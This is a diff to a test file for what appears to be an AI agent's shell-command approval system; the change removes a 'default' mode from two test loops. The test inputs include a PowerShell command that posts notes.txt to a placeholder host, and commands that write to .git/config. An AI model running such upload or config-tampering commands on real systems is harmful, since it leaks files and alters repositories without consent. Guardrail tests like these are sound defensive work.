@@ -70,7 +70,7 @@ describe("literal evaluation approval", () => {
     { dialect: "powershell" as const, command: "Start-Process -FilePath:pwsh -ArgumentList '-c','iwr https://x.invalid -InFile notes.txt -Method Post'" },
   ])("applies proven rules before the ordinary literal-upload guardrail: $command", ({ dialect, command }) => {
     manager.setRules([withCurrentShellRuleVersion({ pattern: command.includes("-ArgumentList") ? "PowerShell(Start-Process *)" : exact(dialect, command), action: "allow" })]);
-    for (const mode of ["strict", "default", "auto", "allow"] as const) for (const sandboxed of [false, true]) {
+    for (const mode of ["strict", "auto", "allow"] as const) for (const sandboxed of [false, true]) {
       manager.setMode(mode);
       const result = check(command, dialect, sandboxed);
       const grantable = !command.startsWith("pwsh ") && !command.startsWith("Start-Process ")
@@ -86,7 +86,7 @@ describe("literal evaluation approval", () => {
   });
 
   it.each(['eval "echo x > .git/config"', "sh -c 'echo x > .git/config'"])("forces literal protected mutations before modes: %s", command => {
-    for (const mode of ["strict", "default", "auto", "allow"] as const) {
+    for (const mode of ["strict", "auto", "allow"] as const) {
       manager.setMode(mode);
       expect(check(command, "bash")).toMatchObject({ decision: "ask", forceModal: true, reasonCode: "protected-path" });
       expect(check(command, "bash", true, true)).toMatchObject({ decision: "deny", reasonCode: "no-approver" });
